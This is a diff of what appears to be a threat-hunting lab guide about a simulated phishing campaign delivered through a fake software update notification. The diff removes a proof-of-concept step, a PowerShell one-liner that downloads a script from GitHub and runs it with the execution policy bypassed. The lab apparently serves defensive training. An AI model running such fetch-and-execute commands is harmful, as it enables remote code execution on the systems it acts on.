@@ -11,18 +11,7 @@
 - **Threat**: Employees report unusual system behavior after clicking on a suspicious software update notification.  
 - **Objective**: Identify the phishing campaign’s scope, mitigate its impact, and strengthen defenses.  
 
----
 
-### 🌐 **PowerShell Payload (POC)**  
-
- 
-📥 **The PowerShell Payload**
-Run the PowerShell command below on your VM **after onboarding it to MDE**:
-```powershell
-Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/TrevinoParker7/Powershell-test-payload-harmless/refs/heads/main/phishingFakeSoftwareUpdate.ps1' -OutFile 'C:\programdata\phishingFakeSoftwareUpdate.ps1';cmd /c powershell.exe -ExecutionPolicy Bypass -File C:\programdata\phishingFakeSoftwareUpdate.ps1
-```
-
-https://github.com/TrevinoParker7/Powershell-test-payload-harmless/blob/main/phishingFakeSoftwareUpdate.ps1
 
 ---
 
